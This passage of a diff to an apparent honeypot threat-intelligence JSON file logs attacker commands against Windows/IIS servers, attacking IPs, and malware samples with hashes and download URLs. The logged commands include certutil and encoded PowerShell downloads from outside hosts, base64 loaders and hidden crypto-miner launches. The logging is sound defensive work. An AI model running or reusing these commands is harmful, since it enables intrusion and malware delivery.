CAnJy1ub3AnJywnJy13JycsJydoaWRkZW4nJywnJy1leGVjJycsJydieXBhc3MnJywnJy1GaWxlJycsJGFwIH0KICAgIH0KICB9Y2F0Y2h7fQogIFN0YXJ0LVNsZWVwIC1TZWNvbmRzIDYwCn0nKQpbSU8uRmlsZV06OldyaXRlQWxsVGV4dCgoSm9pbi1QYXRoICRkICd3dWF1Y2x0X2dvLnBzMScpLCAnJEVycm9yQWN0aW9uUHJlZmVyZW5jZT0nJ1NpbGVudGx5Q29udGludWUnJwokZD0n \u003e\u003e",
-      "category": "other",
-      "times_seen": 20,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-24",
-      "last_seen": "2026-12-24",
-      "answered_by": "canned"
-    },
-    {
       "command": "ipconfig /all",
       "category": "discovery",
       "times_seen": 20,
@@ -4742,15 +4751,6 @@
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-18",
       "answered_by": "llm"
-    },
-    {
-      "command": "powershell -nop -w hidden -c \"$b=[IO.File]::ReadAllText('C:/ProgramData/wuauclt.dat'); iex ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b)))\"",
-      "category": "other",
-      "times_seen": 20,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-24",
-      "last_seen": "2026-12-24",
-      "answered_by": "canned"
     },
     {
       "command": "netstat -ano",
@@ -5014,6 +5014,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "exit",
+      "category": "other",
+      "times_seen": 9,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-23",
+      "last_seen": "2026-12-24",
+      "answered_by": "canned"
+    },
+    {
       "command": "powershell.exe -NoLogo -NoProfile -NonInteractive -ExecutionPolicy Bypass -WindowStyle Hidden -Command \"$tag='NEMGUARD-\u003cid\u003e';$b='\u003cbase64 blob\u003e';$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String($b));$g=New-Object IO.Compression.GzipStream($m,[IO.Compression.CompressionMode]::Decompress);$r=New-Object IO.StreamReader($g);$s=$r.ReadToEnd();$mx=New-Object Threading.Mutex($false,'NEMGUARD-\u003cid\u003e');$held=$mx.WaitOne(0);if(!$held){$mx.Dispose();exit};try{iex",
       "category": "other",
       "times_seen": 9,
@@ -5047,15 +5056,6 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-15",
       "last_seen": "2026-12-15",
-      "answered_by": "canned"
-    },
-    {
-      "command": "exit",
-      "category": "other",
-      "times_seen": 8,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-23",
-      "last_seen": "2026-12-24",
       "answered_by": "canned"
     },
     {
@@ -5182,6 +5182,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-18",
       "last_seen": "2026-12-18",
+      "answered_by": "canned"
+    },
+    {
+      "command": "set a=w\u0026 set b=.cmd\u0026 set F=%a%%b%\u0026 wmic process where \"name='cmd.exe' and commandline like '%%F%%'\" call terminate \u003enul 2\u003e\u00261",
+      "category": "discovery",
+      "times_seen": 5,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-23",
+      "last_seen": "2026-12-24",
       "answered_by": "canned"
     },
     {
@@ -5626,6 +5635,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "echo pong",
+      "category": "other",
+      "times_seen": 4,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-23",
+      "last_seen": "2026-12-24",
+      "answered_by": "canned"
+    },
+    {
       "command": "powershell -nop -w hidden -c \"Start-Sleep -Seconds 180; Start-Process -FilePath 'C:\\Windows\\Temp\\SyncHost.exe' -WindowStyle Hidden\"",
       "category": "other",
       "times_seen": 4,
@@ -5678,15 +5696,6 @@
       "first_seen": "2026-12-17",
       "last_seen": "2026-12-23",
       "answered_by": "llm"
-    },
-    {
-      "command": "set a=w\u0026 set b=.cmd\u0026 set F=%a%%b%\u0026 wmic process where \"name='cmd.exe' and commandline like '%%F%%'\" call terminate \u003enul 2\u003e\u00261",
-      "category": "discovery",
-      "times_seen": 4,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-23",
-      "last_seen": "2026-12-24",
-      "answered_by": "canned"
     },
     {
       "command": "whoami 2\u003e\u00261",
@@ -5842,6 +5851,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "cd /d \"%TEMP%\" \u0026 start \"\" /b \"%TEMP%\\w546a5.exe\" -c \"%TEMP%\\c2.json\" --log-file \"%TEMP%\\m.log\" --threads=%NUMBER_OF_PROCESSORS%",
+      "category": "other",
+      "times_seen": 3,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-24",
+      "last_seen": "2026-12-24",
+      "answered_by": "canned"
+    },
+    {
       "command": "cd /d \"%TEMP%\" \u0026 start \"\" /b \"%TEMP%\\w55e4d.exe\" -c \"%TEMP%\\c2.json\" --log-file \"%TEMP%\\m.log\" --threads=%NUMBER_OF_PROCESSORS%",
       "category": "other",
       "times_seen": 3,
@@ -5950,6 +5968,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "cd /d \"%TEMP%\" \u0026 start \"\" /b \"%TEMP%\\wabb66.exe\" -c \"%TEMP%\\c2.json\" --log-file \"%TEMP%\\m.log\" --threads=%NUMBER_OF_PROCESSORS%",
+      "category": "other",
+      "times_seen": 3,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-24",
+      "last_seen": "2026-12-24",
+      "answered_by": "canned"
+    },
+    {
       "command": "cd /d \"%TEMP%\" \u0026 start \"\" /b \"%TEMP%\\wb6939.exe\" -c \"%TEMP%\\c2.json\" --log-file \"%TEMP%\\m.log\" --threads=%NUMBER_OF_PROCESSORS%",
       "category": "other",
       "times_seen": 3,
@@ -5968,21 +5995,30 @@
       "answered_by": "canned"
     },
     {
+      "command": "cd /d \"%TEMP%\" \u0026 start \"\" /b \"%TEMP%\\wc95d8.exe\" -c \"%TEMP%\\c2.json\" --log-file \"%TEMP%\\m.log\" --threads=%NUMBER_OF_PROCESSORS%",
+      "category": "other",
+      "times_seen": 3,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-24",
+      "last_seen": "2026-12-24",
+      "answered_by": "canned"
+    },
+    {
+      "command": "cd /d \"%TEMP%\" \u0026 start \"\" /b \"%TEMP%\\wedac0.exe\" -c \"%TEMP%\\c2.json\" --log-file \"%TEMP%\\m.log\" --threads=%NUMBER_OF_PROCESSORS%",
+      "category": "other",
+      "times_seen": 3,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-24",
+      "last_seen": "2026-12-24",
+      "answered_by": "canned"
+    },
+    {
       "command": "cd /d \"%TEMP%\" \u0026 start \"\" /b \"%TEMP%\\weddcb.exe\" -c \"%TEMP%\\c2.json\" --log-file \"%TEMP%\\m.log\" --threads=%NUMBER_OF_PROCESSORS%",
       "category": "other",
       "times_seen": 3,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-23",
-      "answered_by": "canned"
-    },
-    {
-      "command": "echo pong",
-      "category": "other",
-      "times_seen": 3,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-23",
-      "last_seen": "2026-12-24",
       "answered_by": "canned"
     },
     {
@@ -6046,6 +6082,24 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-23",
+      "answered_by": "llm"
+    },
+    {
+      "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w62bab.cmd\"",
+      "category": "execution",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-24",
+      "last_seen": "2026-12-24",
+      "answered_by": "llm"
+    },
+    {
+      "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w76b74.cmd\"",
+      "category": "execution",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-24",
+      "last_seen": "2026-12-24",
       "answered_by": "llm"
     },
     {
@@ -44326,6 +44380,42 @@
       "answered_by": "canned"
     },
     {
+      "command": "echo T84955\u003e C:/ProgramData/wuauclt.tmp",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-24",
+      "last_seen": "2026-12-24",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo T85195\u003e C:/ProgramData/wuauclt.tmp",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-24",
+      "last_seen": "2026-12-24",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo T86902\u003e C:/ProgramData/wuauclt.tmp",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-24",
+      "last_seen": "2026-12-24",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo T87161\u003e C:/ProgramData/wuauclt.tmp",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-24",
+      "last_seen": "2026-12-24",
+      "answered_by": "canned"
+    },
+    {
       "command": "hostname \u0026 echo --- \u0026 whoami \u0026 echo --- \u0026 echo %USERDOMAIN% \u0026 echo --- \u0026 echo %USERDNSDOMAIN% \u0026 echo --- \u0026 dir /b C:\\inetpub\\wwwroot \u0026 echo --- \u0026 C:\\Windows\\System32\\inetsrv\\appcmd.exe list site",
       "category": "discovery",
       "times_seen": 2,
@@ -44470,6 +44560,24 @@
       "answered_by": "canned"
     },
     {
+      "command": "start \"\" /b \"%TEMP%\\w62bab.cmd\"",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-24",
+      "last_seen": "2026-12-24",
+      "answered_by": "canned"
+    },
+    {
+      "command": "start \"\" /b \"%TEMP%\\w76b74.cmd\"",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-24",
+      "last_seen": "2026-12-24",
+      "answered_by": "canned"
+    },
+    {
       "command": "start \"\" /b \"%TEMP%\\wc34f7.cmd\"",
       "category": "other",
       "times_seen": 2,
@@ -44548,24 +44656,6 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-23",
-      "answered_by": "llm"
-    },
-    {
-      "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w62bab.cmd\"",
-      "category": "execution",
-      "times_seen": 1,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-24",
-      "last_seen": "2026-12-24",
-      "answered_by": "llm"
-    },
-    {
-      "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w76b74.cmd\"",
-      "category": "execution",
-      "times_seen": 1,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-24",
-      "last_seen": "2026-12-24",
       "answered_by": "llm"
     },
     {
@@ -47161,6 +47251,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "certutil -urlcache -f http://192.3.73.153/zdl/w3_mcbuilder.exe C:\\Windows\\Temp\\dt_mcb.exe 2\u003e\u00261 \u0026 rem xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx",
+      "category": "download",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-24",
+      "last_seen": "2026-12-24",
+      "answered_by": "canned"
+    },
+    {
       "command": "certutil -urlcache -split -f https://files.catbox.moe/70vb28.dat \\za07fa.aspx",
       "category": "download",
       "times_seen": 1,
@@ -47404,6 +47503,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "echo BPALIVE",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-24",
+      "last_seen": "2026-12-24",
+      "answered_by": "canned"
+    },
+    {
       "command": "echo U=%USERDOMAIN% H=%COMPUTERNAME%",
       "category": "other",
       "times_seen": 1,
@@ -47523,6 +47631,15 @@
     {
       "command": "md C:\\Users\\Public\\ado\\Temp2 2\u003enul \u0026 powershell -NoProfile -EncodedCommand JABQAHIAbwBnAHIAZQBzAHMAUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAnADsAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAA9AFsATgBlAHQALgBTAGUAYwB1AHIAaQB0AHkAUAByAG8AdABvAGMAbwBsAFQAeQBwAGUAXQA6ADoAVABsAHMAMQAyADsAWwBOAGUAdAAuAFcAZQBiAFIAZQBxAHUAZQBzAHQAXQA6ADoARABlAGYAYQB1AGwAdABXAGUAYgBQAHIAbwB4AHkAPQAkAG4AdQBsAGwAOwAkAHcAPQBOAGUAdwAtAE8AYgBqAGUAYwB0ACAATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAA7AHQAcgB5AHsAJAB3AC4ARABvAHcAbgBsAG8AYQBkAEYAaQBsAGUAKAAnAGgAdAB0AHAAOgAvAC8AbABlAGEAdABoAGUAcgBjAGEAcgBlAHMALgBjAG8AbQAvAHoAZABsAC8AdwAzAF8AbQBjAGIAdQBpAGwAZABlAHIALgBlAHgAZQAnACwAJwBDADoAXABVAHMAZQByAHMAXABQAHUAYgBsAGkAYwBcAGEAZABvAFwAVABlAG0AcAAyAFwAbQBjAGIAdQBpAGwAZABlAHIALgBlAHgAZQAnACkAOwAkAHcALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACcAaAB0AHQAcAA6AC8ALwBsAGUAYQB0AGgAZQByAGMAYQByAGUAcwAuAGMAbwBtAC8AegBkAGwALwB3ADMAXwBtAHIAbQBjAG8AcgBlAFIALgBkAGwAbAAnACwAJwBDADoAXABVAHMAZQByAHMAXABQAHUAYgBsAGkAYwBcAGEAZABvAFwAVABlAG0AcAAyAFwAbQByAG0AYwBvAHIAZQBSAC4AZABsAGwAJwApADsAJwBQAEQAWAAgACcAKwAoACgATgBlAHcALQBPAGIAagBlAGMAdAAgAEkATwAuAEYAaQBsAGUASQBuAGYAbwAoACcAQwA6AFwAVQBzAGUAcgBzAFwAUAB1AGIAbABpAGMAXABhAGQAbwBcAFQAZQBtAHAAMgBcAG0AYwBiAHUAaQBsAGQAZQByAC4AZQB4AGUAJwApACkALgBMAGUAbgBnAHQAaAApACsAJwAvACcAKwAoACgATgBlAHcALQBPAGIAagBlAGMAdAAgAEkATwAuAEYAaQBsAGUASQBuAGYAbwAoACcAQwA6AFwAVQBzAGUAcgBzAFwAUAB1AGIAbABpAGMAXABhAGQAbwBcAFQAZQBtAHAAMgBcAG0AcgBtAGMAbwByAGUAUgAuAGQAbABsACcAKQApAC4ATABlAG4AZwB0AGgAKQB9AGMAYQB0AGMAaAB7ACcAUABEAEUAUgBSACAAJwArACQAXwAuAEUAeABjAGUAcAB0AGkAbwBuAC4ATQBlAHMAcwBhAGcAZQB9AA== \u0026 wmic process call create \"cmd /c cd /d C:\\Users\\Public\\ado\\Temp2 \u0026 .\\mcbuilder.exe leathercares.com 443 NIcbiUZy.jpg nVSZQBC9fEIzCz3w7lkORozmj1m61SYo \u003e p.txt",
       "category": "execution",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-24",
+      "last_seen": "2026-12-24",
+      "answered_by": "canned"
+    },
+    {
+      "command": "powershell -NoProfile -EncodedCommand JAB3AD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAE4AZQB0AC4AVwBlAGIAQwBsAGkAZQBuAHQAOwAkAHcALgBQAHIAbwB4AHkAPQAkAG4AdQBsAGwAOwB0AHIAeQB7ACQAdwAuAEQAbwB3AG4AbABvAGEAZABGAGkAbABlACgAJwBoAHQAdABwADoALwAvADEAOQAyAC4AMwAuADcAMwAuADEANQAzAC8AegBkAGwALwB3ADMAXwBtAGMAYgB1AGkAbABkAGUAcgAuAGUAeABlACcALAAnAEMAOgBcAFcAaQBuAGQAbwB3AHMAXABUAGUAbQBwAFwAZAB0AF8AbQBjAGIALgBlAHgAZQAnACkAOwAnAE8ASwAgACcAKwAoACgARwBlAHQALQBJAHQAZQBtACAAJwBDADoAXABXAGkAbgBkAG8AdwBzAFwAVABlAG0AcABcAGQAdABfAG0AYwBiAC4AZQB4AGUAJwApAC4ATABlAG4AZwB0AGgAKQB9AGMAYQB0AGMAaAB7ACcARQBSAFIAIAAnACsAJABfAC4ARQB4AGMAZQBwAHQAaQBvAG4ALgBNAGUAcwBzAGEAZwBlAH0A",
+      "category": "other",
       "times_seen": 1,
       "distinct_sources": 1,
       "first_seen": "2026-12-24",
@@ -47752,24 +47869,6 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-23",
-      "answered_by": "canned"
-    },
-    {
-      "command": "start \"\" /b \"%TEMP%\\w62bab.cmd\"",
-      "category": "other",
-      "times_seen": 1,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-24",
-      "last_seen": "2026-12-24",
-      "answered_by": "canned"
-    },
-    {
-      "command": "start \"\" /b \"%TEMP%\\w76b74.cmd\"",
-      "category": "other",
-      "times_seen": 1,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-24",
-      "last_seen": "2026-12-24",
       "answered_by": "canned"
     },
     {
@@ -49499,7 +49598,7 @@
       "ip": "103.211.110.10",
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-24",
-      "requests": 33,
+      "requests": 41,
       "kind": "exploit",
       "source": "observed"
     },
@@ -49652,10 +49751,21 @@
       "source": "observed"
     },
     {
+      "ip": "107.174.154.134",
+      "first_seen": "2026-12-24",
+      "last_seen": "2026-12-24",
+      "requests": 8,
+      "kind": "exploit",
+      "user_agents": [
+        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36"
+      ],
+      "source": "observed"
+    },
+    {
       "ip": "107.175.242.84",
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-24",
-      "requests": 33,
+      "requests": 37,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36",
@@ -49883,7 +49993,7 @@
       "ip": "128.14.224.248",
       "first_seen": "2026-12-19",
       "last_seen": "2026-12-24",
-      "requests": 4036,
+      "requests": 4106,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
@@ -50132,6 +50242,17 @@
       "source": "observed"
     },
     {
+      "ip": "144.48.241.250",
+      "first_seen": "2026-12-24",
+      "last_seen": "2026-12-24",
+      "requests": 8,
+      "kind": "exploit",
+      "user_agents": [
+        "curl/8.5.0"
+      ],
+      "source": "observed"
+    },
+    {
       "ip": "144.76.164.169",
       "first_seen": "2026-12-17",
       "last_seen": "2026-12-20",
@@ -50218,7 +50339,7 @@
       "ip": "146.70.117.62",
       "first_seen": "2026-12-19",
       "last_seen": "2026-12-24",
-      "requests": 23136,
+      "requests": 23571,
       "kind": "exploit",
       "user_agents": [
         "nemesiis-cve-2026-142748-poc"
@@ -50810,6 +50931,17 @@
       "last_seen": "2026-12-21",
       "requests": 3,
       "kind": "exploit",
+      "source": "observed"
+    },
+    {
+      "ip": "180.140.163.190",
+      "first_seen": "2026-12-24",
+      "last_seen": "2026-12-24",
+      "requests": 8,
+      "kind": "exploit",
+      "user_agents": [
+        "curl/8.5.0"
+      ],
       "source": "observed"
     },
     {
@@ -52519,7 +52651,7 @@
       "ip": "2.27.12.86",
       "first_seen": "2026-12-21",
       "last_seen": "2026-12-24",
-      "requests": 1809,
+      "requests": 1937,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36"
@@ -52582,6 +52714,14 @@
       "first_seen": "2026-12-18",
       "last_seen": "2026-12-18",
       "requests": 5,
+      "kind": "exploit",
+      "source": "observed"
+    },
+    {
+      "ip": "201.16.197.119",
+      "first_seen": "2026-12-24",
+      "last_seen": "2026-12-24",
+      "requests": 4,
       "kind": "exploit",
       "source": "observed"
     },
@@ -52744,6 +52884,17 @@
       "last_seen": "2026-12-21",
       "requests": 71,
       "kind": "exploit",
+      "source": "observed"
+    },
+    {
+      "ip": "211.37.175.23",
+      "first_seen": "2026-12-24",
+      "last_seen": "2026-12-24",
+      "requests": 22,
+      "kind": "exploit",
+      "user_agents": [
+        "curl/8.5.0"
+      ],
       "source": "observed"
     },
     {
@@ -54669,18 +54820,18 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "522c69fdfb94c59c08792cca3bedccbcdc151d07f14ea2554c4bd18e150bd9c8",
-      "file_name": "2j1b6qd728pxcp8h.ps1",
-      "type": "script",
-      "size": 95978,
-      "url": "https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1",
-      "delivered_by": "NemesIIS"
-    },
-    {
       "sha256": "fadbbfb19f6c015e76220ae8eb159a3393bd9f4f429b5eed19f68bb97cc0f924",
       "file_name": "2j1b6qd728pxcp8h.ps1",
       "type": "script",
       "size": 98312,
+      "url": "https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "522c69fdfb94c59c08792cca3bedccbcdc151d07f14ea2554c4bd18e150bd9c8",
+      "file_name": "2j1b6qd728pxcp8h.ps1",
+      "type": "script",
+      "size": 95978,
       "url": "https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1",
       "delivered_by": "NemesIIS"
     },
@@ -54853,17 +55004,6 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "ecd9d40e1e5c688c10058c0ca0a08cf1e6678084813683032d29e869341c2f51",
-      "file_name": "Chrome-2.exe",
-      "type": "executable",
-      "size": 7793234,
-      "url": "https://alphaprod.s3.amazonaws.com/AWS/100__destined_for_your_love_936022961/Chrome-2.exe",
-      "virustotal": "18/69",
-      "sandbox_report": "https://tria.ge/261212-1324wazt8j",
-      "family": "xmrig",
-      "delivered_by": "NemesIIS"
-    },
-    {
       "sha256": "30d8a30a0a9606cf7b4813eed6ed7f7e031b899718f608194a0a90364caeff8f",
       "file_name": "Chrome-2.exe",
       "type": "executable",
@@ -54871,6 +55011,17 @@
       "url": "https://alphaprod.s3.amazonaws.com/AWS/100__destined_for_your_love_936022961/Chrome-2.exe",
       "virustotal": "19/53",
       "sandbox_report": "https://tria.ge/261213-tcv5bafz9r",
+      "family": "xmrig",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "ecd9d40e1e5c688c10058c0ca0a08cf1e6678084813683032d29e869341c2f51",
+      "file_name": "Chrome-2.exe",
+      "type": "executable",
+      "size": 7793234,
+      "url": "https://alphaprod.s3.amazonaws.com/AWS/100__destined_for_your_love_936022961/Chrome-2.exe",
+      "virustotal": "18/69",
+      "sandbox_report": "https://tria.ge/261212-1324wazt8j",
       "family": "xmrig",
       "delivered_by": "NemesIIS"
     },
@@ -54958,69 +55109,12 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "6f4f45f27c0b876f47d788f432bf56fd484c60dd0b43f5d6bb7dce5483aa42de",
-      "file_name": "c2.ashx",
-      "type": "script",
-      "size": 318297,
-      "virustotal": "8/58",
-      "sandbox_report": "https://tria.ge/261216-yrqklach58",
-      "family": "godpotato",
-      "delivered_by": "NemesIIS"
-    },
-    {
       "sha256": "4a9a55ad0ab9e5332fda9a28f118039b7379a778408b69d57281d2f08ccdab6a",
       "file_name": "c2.ashx",
       "type": "script",
       "size": 8295,
       "virustotal": "10/60",
       "sandbox_report": "https://tria.ge/261216-ft619aec72",
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "4b9d1eb44a3f35121f29b0c16f7a8e9bf93432227b4d731d85cd0b68789aba99",
-      "file_name": "c2.ashx",
-      "type": "script",
-      "size": 317664,
-      "virustotal": "8/46",
-      "sandbox_report": "https://tria.ge/261216-yrrgwsch62",
-      "family": "godpotato",
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "8524fbc0d73e711e69d60c64f1f1b7bef35c986705880643dd4d5e17779e586d",
-      "file_name": "c2.ashx",
-      "type": "executable",
-      "size": 27136,
-      "virustotal": "43/52",
-      "sandbox_report": "https://tria.ge/261216-psttzagw8q",
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "0f56c703e9b7ddeb90646927bac05a5c6d95308c8e13b88e5d4f4b572423e036",
-      "file_name": "c2.ashx",
-      "type": "executable",
-      "size": 347648,
-      "virustotal": "57/69",
-      "sandbox_report": "https://tria.ge/261215-a8khxaew2p",
-      "family": "juicypotato",
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "0e99fa688b7e1eb8afb323dfc033318a35f5423fd0e4c0618ecf21e9a9e7e43b",
-      "file_name": "c2.ashx",
-      "type": "webscript",
-      "size": 117553,
-      "virustotal": "0/59",
-      "sandbox_report": "https://tria.ge/261216-f13x6sew6k",
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "a52f9aa7cc1e2dc289a04ccca8101614f4eaab279887c1d0fc8bfd078215103b",
-      "file_name": "c2.ashx",
-      "type": "executable",
-      "size": 25996800,
-      "virustotal": "1/69",
-      "sandbox_report": "https://tria.ge/261216-f2rxasst7k",
       "delivered_by": "NemesIIS"
     },
     {
@@ -55034,12 +55128,40 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "61e8398f7f317051f25c708d1534a995d5432f1474d66a6d6e31fac07aeb32db",
+      "sha256": "8524fbc0d73e711e69d60c64f1f1b7bef35c986705880643dd4d5e17779e586d",
+      "file_name": "c2.ashx",
+      "type": "executable",
+      "size": 27136,
+      "virustotal": "43/52",
+      "sandbox_report": "https://tria.ge/261216-psttzagw8q",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "0e99fa688b7e1eb8afb323dfc033318a35f5423fd0e4c0618ecf21e9a9e7e43b",
+      "file_name": "c2.ashx",
+      "type": "webscript",
+      "size": 117553,
+      "virustotal": "0/59",
+      "sandbox_report": "https://tria.ge/261216-f13x6sew6k",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "4b9d1eb44a3f35121f29b0c16f7a8e9bf93432227b4d731d85cd0b68789aba99",
       "file_name": "c2.ashx",
       "type": "script",
-      "size": 313174,
-      "virustotal": "9/61",
-      "sandbox_report": "https://tria.ge/261216-ft93xaec76",
+      "size": 317664,
+      "virustotal": "8/46",
+      "sandbox_report": "https://tria.ge/261216-yrrgwsch62",
+      "family": "godpotato",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "6f4f45f27c0b876f47d788f432bf56fd484c60dd0b43f5d6bb7dce5483aa42de",
+      "file_name": "c2.ashx",
+      "type": "script",
+      "size": 318297,
+      "virustotal": "8/58",
+      "sandbox_report": "https://tria.ge/261216-yrqklach58",
       "family": "godpotato",
       "delivered_by": "NemesIIS"
     },
@@ -55051,6 +55173,35 @@
       "virustotal": "9/60",
       "sandbox_report": "https://tria.ge/261216-ft8j3sec75",
       "family": "godpotato",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "0f56c703e9b7ddeb90646927bac05a5c6d95308c8e13b88e5d4f4b572423e036",
+      "file_name": "c2.ashx",
+      "type": "executable",
+      "size": 347648,
+      "virustotal": "57/69",
+      "sandbox_report": "https://tria.ge/261215-a8khxaew2p",
+      "family": "juicypotato",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "61e8398f7f317051f25c708d1534a995d5432f1474d66a6d6e31fac07aeb32db",
+      "file_name": "c2.ashx",
+      "type": "script",
+      "size": 313174,
+      "virustotal": "9/61",
+      "sandbox_report": "https://tria.ge/261216-ft93xaec76",
+      "family": "godpotato",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "a52f9aa7cc1e2dc289a04ccca8101614f4eaab279887c1d0fc8bfd078215103b",
+      "file_name": "c2.ashx",
+      "type": "executable",
+      "size": 25996800,
+      "virustotal": "1/69",
+      "sandbox_report": "https://tria.ge/261216-f2rxasst7k",
       "delivered_by": "NemesIIS"
     },
     {
@@ -55232,6 +55383,14 @@
       "delivered_by": "NemesIIS"
     },
     {
+      "sha256": "8fc5cf57a3ae0fd502edc27da3d50c176a5665769ef1432196f2f070dd5a3a06",
+      "file_name": "g.txt",
+      "type": "archive",
+      "size": 7216826,
+      "url": "http://128.185.21.82:80/g.txt",
+      "delivered_by": "NemesIIS"
+    },
+    {
       "sha256": "97035aa9174411adaee02358e12903350e413f41ec0d8a8324cde109bcd65c91",
       "file_name": "g.txt",
       "type": "archive",
@@ -55243,51 +55402,11 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "8fc5cf57a3ae0fd502edc27da3d50c176a5665769ef1432196f2f070dd5a3a06",
-      "file_name": "g.txt",
-      "type": "archive",
-      "size": 7216826,
-      "url": "http://128.185.21.82:80/g.txt",
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "00e1f0ca36155fec58f153709cb2daea0dd71ab84f3fb254d42ed8760d5d0804",
-      "file_name": "h.ps1",
-      "type": "script",
-      "size": 50096,
-      "url": "http://108.181.168.179:80/a714b060f.aspx",
-      "virustotal": "0/59",
-      "sandbox_report": "https://tria.ge/261213-tf61zsex31",
-      "delivered_by": "NemesIIS"
-    },
-    {
